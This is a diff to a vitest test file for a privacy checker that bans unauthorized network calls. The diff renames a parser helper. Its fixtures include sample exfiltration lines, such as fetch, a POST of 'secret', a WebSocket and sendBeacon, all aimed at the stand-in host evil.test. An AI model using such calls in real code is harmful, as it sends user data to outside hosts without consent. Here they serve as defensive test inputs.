@@ -1,6 +1,6 @@
 import { parseSync } from "oxc-parser";
 import { describe, expect, it } from "vitest";
-import { parseSource } from "../shared/ast.mjs";
+import { parseModule } from "../shared/ast.mjs";
 import { FETCH_EVASIONS } from "../shared/vitest/evasions.mjs";
 import { checkPrivacyNoninterference } from "./privacy.mjs";
 
@@ -37,14 +37,14 @@ const FORBIDDEN = [
 
 describe("security/privacy.mjs", () => {
   it("enforces noninterference (GET-only omit fetch in opfs, bans body/POST/WebSocket/sendBeacon)", () => {
-    const unauthorizedFetch = parseSource("src/app/api/leak.ts", 'fetch("https://evil.test");');
-    const postInOpfs = parseSource(
+    const unauthorizedFetch = parseModule("src/app/api/leak.ts", 'fetch("https://evil.test");');
+    const postInOpfs = parseModule(
       "src/features/ocr/api/cache/opfs.ts",
       'fetch(url, { method: "POST", body: "secret", credentials: "omit" });',
     );
-    const ws = parseSource("src/app/api/ws.ts", 'new WebSocket("wss://evil.test");');
-    const beacon = parseSource("src/app/api/b.ts", 'navigator.sendBeacon("https://evil.test");');
-    const safeOpfs = parseSource(
+    const ws = parseModule("src/app/api/ws.ts", 'new WebSocket("wss://evil.test");');
+    const beacon = parseModule("src/app/api/b.ts", 'navigator.sendBeacon("https://evil.test");');
+    const safeOpfs = parseModule(
       "src/features/ocr/api/cache/opfs.ts",
       'fetch(url, { mode: "cors", credentials: "omit" });',
     );
@@ -57,7 +57,7 @@ describe("security/privacy.mjs", () => {
 
   it("reports every value it matches on when the code uses it", () => {
     for (const [code, expected] of FORBIDDEN) {
-      const errors = checkPrivacyNoninterference([parseSource(MODEL, code)], []);
+      const errors = checkPrivacyNoninterference([parseModule(MODEL, code)], []);
       expect(
         errors.some((error) => error.includes(expected)),
         `${code} -> ${errors}`,
@@ -70,7 +70,7 @@ describe("security/privacy.mjs", () => {
       'const has = typeof XMLHttpRequest !== "undefined";',
       'const has = typeof fetch === "function";',
     ]) {
-      expect(checkPrivacyNoninterference([parseSource(MODEL, code)], []), code).toEqual([]);
+      expect(checkPrivacyNoninterference([parseModule(MODEL, code)], []), code).toEqual([]);
     }
   });
 });
